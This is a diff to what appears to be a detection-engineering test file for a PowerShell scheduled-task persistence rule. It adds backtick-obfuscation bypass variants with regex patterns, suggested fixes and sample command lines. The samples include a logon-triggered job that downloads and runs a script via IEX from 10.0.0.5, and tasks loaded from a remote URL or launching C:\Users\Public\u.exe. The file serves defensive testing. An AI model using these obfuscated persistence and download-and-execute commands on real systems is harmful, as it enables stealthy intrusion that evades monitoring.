@@ -35,13 +35,26 @@ sources:
   - id: dosfuscation
     title: D. Bohannon, DOSfuscation (2018) - double quotes inside arguments change nothing at run time and stay in the logged command line
     url: https://www.exploit-db.com/docs/44347
+  - id: special-characters
+    title: Microsoft Learn, about_Special_Characters (the backtick is the escape character; the sequences it begins are listed)
+    url: https://learn.microsoft.com/powershell/module/microsoft.powershell.core/about/about_special_characters?view=powershell-5.1
+  - id: invoke-obfuscation
+    title: D. Bohannon, Invoke-Obfuscation (2016) - token obfuscation with ticks inside command names and arguments
+    url: https://github.com/danielbohannon/Invoke-Obfuscation
 
 define:
   powershell: '.*\\(?:{i:powershell.exe}|{i:pwsh.exe})'
   register: '(?:{i:Register-ScheduledTask}|{i:Set-ScheduledTask})'
   action: '{i:New-ScheduledTaskAction}'
   any: '[\s\S]*'
+  # {tick:text} is text as PowerShell reads it with backticks inside (docs/CERTIFY.md)
   job: '{i:Register-ScheduledJob}'
+  ticked_job: '{tick:Register-ScheduledJob}'
+  ticked_register: '(?:{tick:Register-ScheduledTask}|{tick:Set-ScheduledTask})'
+  ticked_action: '{tick:New-ScheduledTaskAction}'
+  ticked_path: '`*[\\/](?:{tick:AppData}|{tick:ProgramData}|{tick:Users}`*[\\/]{tick:Public}|{tick:Windows}`*[\\/]{tick:Temp}|{tick:Downloads})`*[\\/]'
+  ticked_url: '{tick:http}(?:{tick:s})?`*:`*/`*/'
+  ticked_variable: '\$\{{tick:env:}(?:{tick:TEMP}|{tick:APPDATA})\}'
   payload: '(?:{i:$env:TEMP}|{i:$env:APPDATA}|{i:http://}|{i:https://}|[\\/](?:{i:AppData}|{i:ProgramData}|{i:Users}[\\/]{i:Public}|{i:Windows}[\\/]{i:Temp}|{i:Downloads})[\\/])'
 
 variants:
@@ -150,3 +163,97 @@ variants:
     examples:
       - Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe'
         CommandLine: 'powershell.exe -c Register-Sched"uled"Task -TaskName u -Action (New-ScheduledTaskAction -Execute calc.exe)'
+
+  - name: Backtick inside the cmdlet name
+    expect: bypass
+    why: >-
+      The backtick is PowerShell's escape character, and before a character that begins no escape
+      sequence it stands for that character alone [special-characters], so Register-Sc`heduledTask runs
+      Register-ScheduledTask [register-scheduledtask]; breaking a name this way is a known way round text
+      matching [invoke-obfuscation]. Windows PowerShell 5.1 on a lab host took a backtick inside a command
+      name wherever the next character was no lower-case escape letter, and before such a letter written
+      as a capital (detect/evasion/programs.yml).
+    reason: The rule looks for the cmdlet names as unbroken text in the raw command line.
+    fix: Remove the backticks from the command line before matching (a normalized field).
+    sources: [special-characters, invoke-obfuscation, register-scheduledtask]
+    event:
+      Image: '.*\\{i:powershell.exe}'
+      CommandLine:
+        match:
+          - '{any}{ticked_register}{any}'
+          - '{any}(?:{ticked_action}|{payload}){any}'
+          - '{any}`{any}'
+    examples:
+      - Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe'
+        CommandLine: 'powershell.exe -c Register-Sc`heduledTask -TaskName u -Action (New-Schedu`ledTaskAction -Execute calc.exe)'
+      - Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe'
+        CommandLine: 'powershell.exe -c Register-ScheduledTask -TaskName u -Action (New-Schedul`EdTaskAction -Execute calc.exe)'
+
+  - name: Backtick inside the payload path or URL
+    expect: bypass
+    why: >-
+      In a word written bare or in double quotes a backtick before a character that begins no escape
+      sequence stands for that character alone [special-characters], so C:\Users\Pub`lic\t.xml is
+      C:\Users\Public\t.xml and https`://host is https://host; inside a braced variable name it does the
+      same, so ${env:TE`MP} is $env:TEMP [about-variables]. Windows PowerShell 5.1 on a lab host read each
+      of them that way (detect/evasion/programs.yml). Here the task comes from XML, so no
+      New-ScheduledTaskAction appears [register-scheduledtask].
+    reason: The rule reads the payload's folder names, URL scheme and variable name as unbroken text.
+    fix: Remove the backticks from the command line before matching (a normalized field).
+    sources: [special-characters, about-variables, register-scheduledtask]
+    event:
+      Image: '.*\\{i:powershell.exe}'
+      CommandLine:
+        match:
+          - '{any}{ticked_register}{any}'
+          - '{any}(?:{ticked_path}|{ticked_url}|{ticked_variable}){any}'
+          - '{any}`{any}'
+    examples:
+      - Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe'
+        CommandLine: 'powershell.exe -c Register-ScheduledTask -TaskName u -Xml (Get-Content C:\Users\Pub`lic\u.xml -Raw)'
+      - Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe'
+        CommandLine: 'powershell.exe -c Register-ScheduledTask -TaskName u -Xml (Invoke-WebRequest https`://203.0.113.10/u.xml -UseBasicParsing).Content'
+      - Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe'
+        CommandLine: 'powershell.exe -c Register-ScheduledTask -TaskName u -Xml (Get-Content ${env:TE`MP}\u.xml -Raw)'
+
+  - name: Task Scheduler COM object, backtick inside the ProgID
+    expect: bypass
+    why: >-
+      The ProgID of the TaskService object [taskservice] is a word written bare or in double quotes after
+      New-Object -ComObject, and in such a word a backtick before a character that begins no escape
+      sequence stands for that character alone [special-characters], so Sched`ule.Service is
+      Schedule.Service. Windows PowerShell 5.1 on a lab host read a bare word and a double-quoted one that
+      way (detect/evasion/programs.yml); the method name RegisterTaskDefinition takes no backtick.
+    reason: The rule knows only the ScheduledTasks cmdlets, and a reader of the ProgID as unbroken text misses it too.
+    fix: Read Schedule.Service with backticks removed, with RegisterTaskDefinition on the same command line.
+    sources: [taskservice, com-registration, special-characters]
+    event:
+      Image: '.*\\{i:powershell.exe}'
+      CommandLine:
+        match:
+          - '{any}{tick:Schedule.Service}{any}{i:RegisterTaskDefinition}{any}'
+          - '{any}`{any}'
+    examples:
+      - Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe'
+        CommandLine: 'powershell.exe -c "$s=New-Object -ComObject Sched`ule.Service;$s.Connect();$t=$s.NewTask(0);$a=$t.Actions.Create(0);$a.Path=''C:\Users\Public\u.exe'';$s.GetFolder(''\'').RegisterTaskDefinition(''Updater'',$t,6,$null,$null,3)"'
+
+  - name: Register-ScheduledJob, backtick inside the name
+    expect: bypass
+    why: >-
+      Register-ScheduledJob [register-scheduledjob] written with a backtick inside it, as in
+      Register-Sche`duledJob: in a command name a backtick before a character that begins no escape
+      sequence stands for that character alone [special-characters]. Windows PowerShell 5.1 on a lab host
+      read command names that way (detect/evasion/programs.yml). As for the plain name, the command line
+      also names a payload the rule already treats as suspicious.
+    reason: The rule knows only the ScheduledTasks cmdlets, and a reader of the cmdlet name as unbroken text misses it too.
+    fix: Read Register-ScheduledJob with backticks removed, beside a payload, for powershell.exe.
+    sources: [register-scheduledjob, special-characters]
+    event:
+      Image: '.*\\{i:powershell.exe}'
+      CommandLine:
+        match:
+          - '{any}(?:{ticked_job}{any}{payload}|{payload}{any}{ticked_job}){any}'
+          - '{any}`{any}'
+    examples:
+      - Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe'
+        CommandLine: 'powershell.exe -c "Register-Sche`duledJob -Name Updater -ScriptBlock { IEX (iwr http://10.0.0.5/a.ps1) } -Trigger (New-JobTrigger -AtLogOn)"'
